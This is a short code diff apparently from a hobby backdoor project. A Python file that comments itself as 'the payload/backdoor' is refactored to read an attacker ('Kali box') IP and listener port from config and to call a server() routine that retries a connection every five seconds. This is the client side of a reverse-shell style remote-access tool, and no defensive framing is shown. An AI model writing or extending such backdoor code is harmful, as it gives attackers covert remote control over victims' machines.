@@ -6,9 +6,10 @@ import time
 
 import config
 
-#this is the payload/backdoor
+# this is the payload/backdoor
 
-remote_ip = config.KALI_BOX_IP
+KALI_BOX_IP = config.KALI_BOX_IP
+LISTENER_PORT = config.LISTENER_PORT
 
             
 def send(data):
@@ -46,5 +47,5 @@ def server(ip, port):
             print(f"Connection refused, retrying in 5 seconds...")
             time.sleep(5)  # Wait and retry
             
-server(remote_ip, LISTENER_PORT)
+server(KALI_BOX_IP, LISTENER_PORT)
 run()
